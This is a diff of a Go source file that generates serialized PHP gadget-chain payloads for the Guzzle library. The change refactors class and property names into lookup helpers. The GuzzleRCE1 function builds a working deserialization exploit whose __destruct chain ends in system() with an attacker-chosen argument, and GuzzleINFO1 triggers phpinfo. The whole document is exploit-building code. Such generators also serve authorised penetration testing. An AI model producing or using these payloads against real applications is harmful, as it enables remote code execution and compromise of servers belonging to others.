@@ -9,25 +9,25 @@ package php
 // resolves to system(parameter). Vector: __destruct.
 func GuzzleRCE1(function, parameter string) []byte {
 	handlerStack := Object(
-		"GuzzleHttp\\HandlerStack",
-		Priv("GuzzleHttp\\HandlerStack", "handler", Str(parameter)),
-		Priv("GuzzleHttp\\HandlerStack", "stack", ArrayOf(
+		phpClass("Guzzle.HandlerStack"),
+		Priv(phpClass("Guzzle.HandlerStack"), phpProp("handler"), Str(parameter)),
+		Priv(phpClass("Guzzle.HandlerStack"), phpProp("stack"), ArrayOf(
 			Entry(Int(0), ArrayOf(Entry(Int(0), Str(function)))),
 		)),
-		Priv("GuzzleHttp\\HandlerStack", "cached", Bool(false)),
+		Priv(phpClass("Guzzle.HandlerStack"), phpProp("cached"), Bool(false)),
 	)
 
 	return Dump(Object(
-		"GuzzleHttp\\Psr7\\FnStream",
-		Priv("GuzzleHttp\\Psr7\\FnStream", "methods", ArrayOf(
-			Entry(Str("close"), ArrayOf(
+		phpClass("Guzzle.FnStream"),
+		Priv(phpClass("Guzzle.FnStream"), phpProp("methods"), ArrayOf(
+			Entry(Str(phpFunc("close")), ArrayOf(
 				Entry(Int(0), handlerStack),
-				Entry(Int(1), Str("resolve")),
+				Entry(Int(1), Str(phpFunc("resolve"))),
 			)),
 		)),
-		Pub("_fn_close", ArrayOf(
+		Pub(phpProp("_fn_close"), ArrayOf(
 			Entry(Int(0), Ref(4)),
-			Entry(Int(1), Str("resolve")),
+			Entry(Int(1), Str(phpFunc("resolve"))),
 		)),
 	))
 }
@@ -37,7 +37,7 @@ func GuzzleRCE1(function, parameter string) []byte {
 // parameters; the chain is fixed-shape.
 func GuzzleINFO1() []byte {
 	return Dump(Object(
-		"GuzzleHttp\\Psr7\\FnStream",
-		Pub("_fn_close", Str("phpinfo")),
+		phpClass("Guzzle.FnStream"),
+		Pub(phpProp("_fn_close"), Str(phpFunc("phpinfo"))),
 	))
 }
